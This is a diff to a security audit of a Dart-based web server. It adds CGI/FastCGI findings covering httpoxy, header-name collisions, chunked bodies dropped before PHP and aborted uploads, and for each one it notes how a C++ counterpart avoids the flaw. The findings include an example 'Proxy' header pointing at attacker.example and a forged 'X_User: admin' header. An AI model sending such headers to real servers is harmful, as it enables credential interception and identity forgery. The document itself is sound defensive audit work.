@@ -16,6 +16,10 @@ Dart QUIC stack are tracked separately in
 | A6 | Medium | Reverse proxy | No upstream response timeout: a silent upstream holds the request (and its worker resources) indefinitely |
 | A7 | High | Reverse proxy | gzip responses are decompressed but still labelled `Content-Encoding: gzip`, so clients cannot decode them |
 | A8 | Medium | Reverse proxy | Upstream TLS certificates are never verified (`badCertificateCallback` returns true for every upstream) |
+| A9 | High | CGI / FastCGI | httpoxy: a `Proxy` request header becomes `HTTP_PROXY`, the outbound proxy setting of PHP HTTP clients (CVE-2016-5385) |
+| A10 | Medium | CGI / FastCGI | `X_User` becomes `HTTP_X_USER` just like `X-User`, so clients can forge fields a front end strips or sets |
+| A11 | Medium | CGI / FastCGI | Request bodies without Content-Length (chunked HTTP/1.1, HTTP/3) reach PHP empty: no `CONTENT_LENGTH`, so `$_POST` and `php://input` are empty |
+| A12 | Low | CGI / FastCGI | A client that aborts an upload leaves the script running on a truncated body that it treats as complete |
 
 ## A1. PHP source disclosure through Windows name aliases
 
@@ -163,6 +167,67 @@ they are added, verification will be on by default.
   connection would be open to request smuggling. cpp-apache's proxy
   enforces the length itself, and never writes past it.
 
+## CGI and FastCGI (A9-A12)
+
+**Location:** `lib/src/php/cgi_params.dart` (`buildCgiParams`), shared by
+`cgi_backend.dart` (php-cgi) and `fastcgi.dart` (php-fpm). A9-A11 were
+reproduced against an unmodified dart-apache (`dart run
+bin/dart_apache.dart --root=DIR`, PHP 8.3 php-cgi) with a script printing
+`getenv('HTTP_PROXY')`, `$_SERVER['HTTP_X_USER']`, `CONTENT_LENGTH`,
+`php://input` and `$_POST`.
+
+### A9. httpoxy
+
+Every request field becomes `HTTP_<NAME>`, so `Proxy:
+http://attacker.example:8080` arrives as
+`HTTP_PROXY='http://attacker.example:8080'`. Guzzle, curl wrappers and many
+other HTTP clients read `HTTP_PROXY` from the environment as their outbound
+proxy, so any request the PHP application makes (payment APIs, OAuth token
+exchanges) goes through the attacker with its credentials (CVE-2016-5385
+and related CVEs).
+
+**cpp-apache:** the `Proxy` field is never passed (as Apache and nginx do
+since 2016).
+
+### A10. Underscore field names collide with hyphenated ones
+
+The name mapping (`toUpperCase().replaceAll('-', '_')`) sends both
+`X-User` and `X_User` to `HTTP_X_USER`. A request with only `X_User: admin`
+arrived as `HTTP_X_USER='admin'`. When a front end (an authenticating proxy,
+a CDN) strips or sets `X-User`, it does not touch `X_User`, so clients can
+forge the variable the application trusts.
+
+**cpp-apache:** fields whose names have anything but letters, digits and
+`-` are not passed (Apache 2.4 and nginx's default
+`underscores_in_headers off` do the same).
+
+### A11. Bodies without Content-Length are lost
+
+`CONTENT_LENGTH` is set only when the request declared one. A chunked POST
+(`a=1&b=2`) arrived with `CONTENT_LENGTH=NULL`, an empty `php://input` and
+an empty `$_POST`; the same body with `Content-Length: 7` worked. php-cgi
+and php-fpm read the body only up to `CONTENT_LENGTH`. HTTP/3 requests need
+no Content-Length either (the stream end marks the body end), so uploads
+from HTTP/3 clients that omit it, and `fetch()` with streamed bodies, are
+silently dropped.
+
+**cpp-apache:** a body of unknown length is read first (up to
+`--max-body`) and passed with its exact `CONTENT_LENGTH`. A declared
+length is enforced: a body that differs from it gets 400 and never reaches
+the script.
+
+### A12. Aborted uploads still run (code review)
+
+`exchange.body.pipe(process.stdin).catchError((_) {})` (CGI) and the
+`catch` in `_pumpStdin` (FastCGI, which then sends the empty STDIN record)
+end the script's input normally when the client goes away. The script runs
+on a truncated body that it takes as complete; PHP parses it into `$_POST`
+and the application may act on half a form.
+
+**cpp-apache:** a client that goes away kills the CGI process (and its
+job) or aborts the FastCGI request, so the script never sees a truncated
+body as complete.
+
 ## Intentional differences (not defects)
 
 - **Symlinks and junctions leaving the document root:** dart-apache checks
@@ -176,3 +241,9 @@ they are added, verification will be on by default.
   `--php-fpm`, `--cgi`, `--fastcgi`). Without one, `index.php` is not an
   index, and `.php`, `.phtml` and `.phar` files get 403, so a deployment that
   forgot its PHP handler does not publish its code.
+- **Script output without a head:** dart-apache sends output that has no
+  header block as a 200 body. cpp-apache answers 502, as Apache ("premature
+  end of script headers") and nginx do, and logs the script's stderr.
+- **FastCGI connections:** dart-apache opens one connection per request.
+  cpp-apache does the same by default (like nginx), and keeps up to N with
+  `--fastcgi-pool=N` (`FCGI_KEEP_CONN`).
